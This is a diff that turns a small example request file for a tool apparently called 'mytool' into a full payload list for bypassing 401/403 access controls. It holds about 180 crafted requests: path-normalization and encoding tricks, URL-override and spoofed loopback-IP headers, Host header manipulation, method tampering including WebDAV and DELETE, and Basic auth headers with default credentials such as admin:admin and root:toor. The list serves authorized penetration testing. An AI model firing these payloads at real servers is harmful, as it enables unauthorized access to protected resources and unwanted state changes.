@@ -1,13 +1,200 @@
-# One request case per line. Blank lines and lines starting with # are ignored.
-# Placeholders: {base} and {path}
-# Options: -H "Header: Value" (repeatable) and "| METHOD" (default GET)
+# mytool request cases for 401/403 access-control bypass testing.
+# Format: {base}/{path} [-H "Name: Value" ...] [| METHOD]
+# Blank lines and lines starting with # are ignored.
+# Techniques collected from HackTricks 401/403 bypasses, byp4xx and PayloadsAllTheThings.
+# Warning: POST, PUT, PATCH, DELETE and WebDAV methods can change server state.
 
+# --- Baseline ---
 {base}/{path}
-{base}/{path}test
 {base}/{path}/
-{base}/{path} -H "Myheader: value"
-{base}/{path} -H "X-Custom-One: value1" -H "X-Custom-Two: value2"
-{base}/{path} | POST
+{base}//{path}//
+
+# --- Dot segments and duplicate slashes ---
+{base}/./{path}
+{base}/./{path}/
+{base}/./{path}/./
+{base}/.//{path}//.
+{base}///{path}///
+{base}/{path}/.
+{base}/{path}/./
+{base}/{path}/..
+{base}/{path}/../
+{base}/{path}/../../
+{base}/{path}/../../../
+{base}/{path}//.
+
+# --- Encoded dots and slashes ---
+{base}/%2e/{path}
+{base}/%2e%2e/{path}
+{base}/%2e%2e%2f{path}
+{base}/%2e%2e%2f%2e%2e%2f{path}
+{base}/%252e/{path}
+{base}/%252e%252e%252f{path}
+{base}/%2f{path}
+{base}/%2f%2f{path}
+{base}/%5c{path}
+{base}/{path}%2f
+{base}/{path}%2f..
+{base}/{path}%2f%2e%2e
+{base}/{path}%2e%2e%2f
+{base}/{path}/%2e%2e/
+
+# --- Semicolons and matrix parameters ---
+{base}/{path};
+{base}/{path};/
+{base}/{path};foo=bar
+{base}/{path};foo=bar/
+{base}/;/{path}
+{base}/;/%2f{path}
+{base}/;%2f..%2f{path}
+{base}/.;/{path}
+{base}/.;/{path}/.;/
+{base}/..;/{path}
+{base}/{path}..;/
+{base}/{path}..;
+{base}/{path}/..;/
+
+# --- Backslashes ---
+{base}/{path}%5c
+{base}/{path}%5c..
+{base}/{path}%5c..%5c
+{base}/..%5c{path}
+{base}/%5c%5c{path}
+
+# --- Suffixes and separators ---
+{base}/{path}%20
+{base}/{path}%09
+{base}/{path}%0a
+{base}/{path}%0d
+{base}/{path}%00
+{base}/{path}%00/
+{base}/{path}%00.html
+{base}/{path}%25
+{base}/{path}%26
+{base}/{path}%23
+{base}/{path}%3f
+{base}/{path}?
+{base}/{path}??
+{base}/{path}???
+{base}/{path}?debug=1
+{base}/{path}/?anything
+{base}/{path}/*
+{base}/{path}~
+{base}/{path}/.randomstring
+
+# --- Extension tricks ---
+{base}/{path}.html
+{base}/{path}.htm
+{base}/{path}.php
+{base}/{path}.asp
+{base}/{path}.aspx
+{base}/{path}.jsp
+{base}/{path}.json
+{base}/{path}.xml
+{base}/{path}.txt
+{base}/{path}.bak
+
+# --- Unicode and overlong encodings ---
+{base}/%ef%bc%8f{path}
+{base}/%ef%bc%8f{path}/.
+{base}/{path}%ef%bc%8f
+{base}/{path}%e2%80%8b
+{base}/{path}%e2%80%8c
+{base}/{path}%c0%af
+{base}/%c0%af{path}
+
+# --- URL and path override headers ---
+{base} -H "X-Original-URL: /{path}"
+{base} -H "X-Rewrite-URL: /{path}"
+{base}/{path} -H "X-Original-URL: /{path}"
+{base}/{path} -H "X-Rewrite-URL: /{path}"
+{base}/{path} -H "X-Original-URL: {base}/{path}"
+{base}/{path} -H "X-Rewrite-URL: {base}/{path}"
+{base}/{path} -H "X-Forwarded-Prefix: /{path}"
+{base}/{path} -H "X-HTTP-DestinationURL: /{path}"
+{base}/{path} -H "Request-Uri: /{path}"
+{base}/{path} -H "X-Proxy-Url: /{path}"
+{base}/{path} -H "Proxy-Url: /{path}"
+{base} -H "X-Original-URL: /{path}" -H "X-Forwarded-For: 127.0.0.1"
+{base} -H "X-Rewrite-URL: /{path}" -H "X-Forwarded-For: 127.0.0.1"
+{base}/{path} -H "X-Original-URL: /{path}" -H "X-Rewrite-URL: /{path}"
+
+# --- Proxy and origin IP headers ---
+{base}/{path} -H "X-Forwarded-For: 127.0.0.1"
+{base}/{path} -H "X-Forwarded-For: 127.0.0.1:80"
+{base}/{path} -H "X-Forwarded-For: 127.0.0.1, 10.0.0.1"
+{base}/{path} -H "X-Forwarded-For: 2130706433"
+{base}/{path} -H "X-Forwarded-For: 0x7f000001"
+{base}/{path} -H "X-Forwarded-For: 0177.0.0.1"
+{base}/{path} -H "X-Forwarded-For: localhost"
+{base}/{path} -H "X-Forwarded-For: http://127.0.0.1"
+{base}/{path} -H "X-Forwarded: 127.0.0.1"
+{base}/{path} -H "X-Real-IP: 127.0.0.1"
+{base}/{path} -H "X-Client-IP: 127.0.0.1"
+{base}/{path} -H "X-Originating-IP: 127.0.0.1"
+{base}/{path} -H "X-Remote-IP: 127.0.0.1"
+{base}/{path} -H "X-Remote-Addr: 127.0.0.1"
+{base}/{path} -H "X-ProxyUser-Ip: 127.0.0.1"
+{base}/{path} -H "Client-IP: 127.0.0.1"
+{base}/{path} -H "True-Client-IP: 127.0.0.1"
+{base}/{path} -H "Cluster-Client-IP: 127.0.0.1"
+{base}/{path} -H "CF-Connecting-IP: 127.0.0.1"
+{base}/{path} -H "X-Custom-IP-Authorization: 127.0.0.1"
+{base}/{path} -H "Forwarded: for=127.0.0.1"
+
+# --- Host header manipulation ---
+{base}/{path} -H "Host: localhost"
+{base}/{path} -H "Host: 127.0.0.1"
+{base}/{path} -H "Host: localhost:80"
+{base}/{path} -H "Host: 127.0.0.1:80"
+{base}/{path} -H "Host: localhost" -H "X-Forwarded-For: 127.0.0.1"
+{base}/{path} -H "Host: localhost" -H "X-Forwarded-Host: localhost"
+{base}/{path} -H "X-Forwarded-Host: 127.0.0.1"
+{base}/{path} -H "X-Forwarded-Host: localhost"
+{base}/{path} -H "X-Forwarded-Server: 127.0.0.1"
+{base}/{path} -H "X-Host: 127.0.0.1"
+{base}/{path} -H "X-HTTP-Host-Override: 127.0.0.1"
+
+# --- Method tampering ---
 {base}/{path} | HEAD
+{base}/{path} | POST
+{base}/{path} | PUT
+{base}/{path} | PATCH
+{base}/{path} | DELETE
 {base}/{path} | OPTIONS
-{base}/{path} -H "Content-Type: application/json" -H "X-Request-ID: 123" | POST
+{base}/{path} | TRACE
+{base}/{path} | PROPFIND
+{base}/{path} | PROPPATCH
+{base}/{path} | MKCOL
+{base}/{path} | COPY
+{base}/{path} | MOVE
+{base}/{path} | LOCK
+{base}/{path} | UNLOCK
+{base}/{path} | REPORT
+{base}/{path} | SEARCH
+{base}/{path} | PURGE
+{base}/{path} | INVENTED
+
+# --- Method override headers ---
+{base}/{path} -H "X-HTTP-Method-Override: GET" | POST
+{base}/{path} -H "X-HTTP-Method-Override: PUT" | POST
+{base}/{path} -H "X-Method-Override: GET" | POST
+{base}/{path} -H "X-HTTP-Method: GET" | POST
+{base}/{path}?_method=GET | POST
+{base}/{path}?_method=PUT | POST
+
+# --- POST content types and size ---
+{base}/{path} -H "Content-Length: 0" | POST
+{base}/{path} -H "Content-Type: application/json" | POST
+{base}/{path} -H "Content-Type: application/x-www-form-urlencoded" | POST
+{base}/{path} -H "Content-Type: text/plain" | POST
+{base}/{path} -H "Content-Type: application/json" -H "X-Requested-With: XMLHttpRequest" | POST
+
+# --- Auth, user agents and misc headers ---
+{base}/{path} -H "Authorization: Basic YWRtaW46YWRtaW4="
+{base}/{path} -H "Authorization: Basic YWRtaW46cGFzc3dvcmQ="
+{base}/{path} -H "Authorization: Basic cm9vdDp0b29y"
+{base}/{path} -H "X-Requested-With: XMLHttpRequest"
+{base}/{path} -H "User-Agent: Googlebot/2.1 (+http://www.google.com/bot.html)"
+{base}/{path} -H "User-Agent: Mozilla/5.0 (compatible; bingbot/2.0; +http://www.bing.com/bingbot.htm)"
+{base}/{path} -H "User-Agent:"
